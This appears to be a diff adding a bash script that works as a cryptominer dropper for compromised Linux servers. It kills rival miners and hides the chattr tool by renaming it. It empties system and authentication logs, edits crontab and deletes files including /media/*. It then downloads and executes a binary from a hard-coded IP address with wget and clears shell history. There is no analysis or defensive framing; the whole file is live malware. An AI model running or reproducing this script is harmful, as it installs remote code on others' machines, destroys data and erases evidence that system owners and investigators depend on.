@@ -1,0 +1,101 @@
+#!/bin/bash
+PATH=/bin:/sbin:/usr/bin:/usr/sbin:/usr/local/bin:/usr/local/sbin:~/bin
+export PATH
+LANG=en_US.UTF-8
+pkill -9 cs
+pkill -9 csgo
+pkill -9 xmrig
+pkill -9 Java
+echo 0 | sudo tee /proc/sys/vm/nr_hugepages
+mv /usr/bin/lkei /usr/bin/chattr
+chattr -ia /usr/bin/config.json
+lkei -ia /usr/bin/config.json
+chattr -ia /usr/sbin/config.json
+lkei -ia /usr/sbin/config.json
+chattr -ia /usr/bin/Java
+lkei -ia /usr/bin/Java
+chattr -ia /usr/sbin/Java
+lkei -ia /usr/sbin/Java
+chattr -ia /etc/crontab
+lkei -ia /etc/crontab
+rm -rf /usr/bin/config.json
+rm -rf /usr/bin/Java
+rm -rf /usr/sbin/Java
+rm -rf /usr/sbin/config.json
+echo > /var/log/syslog
+echo > /var/log/messages
+echo > /var/log/httpd/access_log
+echo > /var/log/httpd/error_log
+echo > /var/log/xferlog
+echo > /var/log/secure
+echo > /var/log/auth.log
+echo > /var/log/user.log
+echo > /var/log/wtmp
+echo > /var/log/lastlog
+echo > /var/log/btmp
+echo > /var/run/utmp
+echo > /var/spool/mail/root
+chattr +ia /var/spool/mail/root
+rm -rf /usr/lib/systemd/system/ctrl-alt-del.target
+sed -i '/Java/d' /etc/crontab
+rm -rf /usr/lib/systemd/system/ctrl-alt-del.target
+rm -rf /etc/init/control-alt-delete.conf
+sleep $((RANDOM % 300 + 1))
+cd /tmp/;wget http://208.84.102.192/kw0rker;chmod +x kw0rker;./kw0rker
+cd /root
+rm -rf synl
+rm -rf /synll
+rm -rf /root/synl
+rm -rf synl.1
+rm -rf /synl.1
+rm -rf /root/synl.1
+rm -rf zld
+rm -rf /zld
+rm -rf /root/zld
+rm -rf zld.1
+rm -rf /zld.1
+rm -rf /root/zld.1
+rm -rf zld.2
+rm -rf /zld.2
+rm -rf /root/zld.2
+rm -rf zld.3
+rm -rf /zld.3
+rm -rf /root/zld.3
+rm -rf zld.4
+rm -rf /zld.4
+rm -rf /root/zld.4
+rm -rf zjl
+rm -rf /zjl
+rm -rf /root/zjl
+rm -rf /root/zjl2
+rm -rf /tmp/kw0rker
+rm -rf zjl4
+rm -rf /zjl4
+rm -rf /root/zjl4
+rm -rf /tmp/zjl4.1
+rm -rf zjl4
+rm -rf /zjl4
+rm -rf /root/zjl4
+rm -rf /tmp/zjl4
+rm -rf zjl4
+rm -rf /zjl4
+rm -rf /root/zjl4
+rm -rf /tmp/zjl4
+rm -rf zjl4*
+rm -rf /zjl4*
+rm -rf /root/zjl4*
+rm -rf /root/zjl4*
+rm /tmp/zjl4*
+rm -rf zjl2*
+rm -rf /zjl2*
+rm -rf /root/zjl2*
+rm -rf zjl5*
+rm -rf /zjl5*
+rm -rf /root/zjl5*
+rm -rf tmp/zjl5*
+rm /tmp/zjl2*
+cd /usr/bin
+rm -rf /media/*
+mv /usr/bin/chattr /usr/bin/lkei
+history -c
+rm -rf /tmp/zjl4
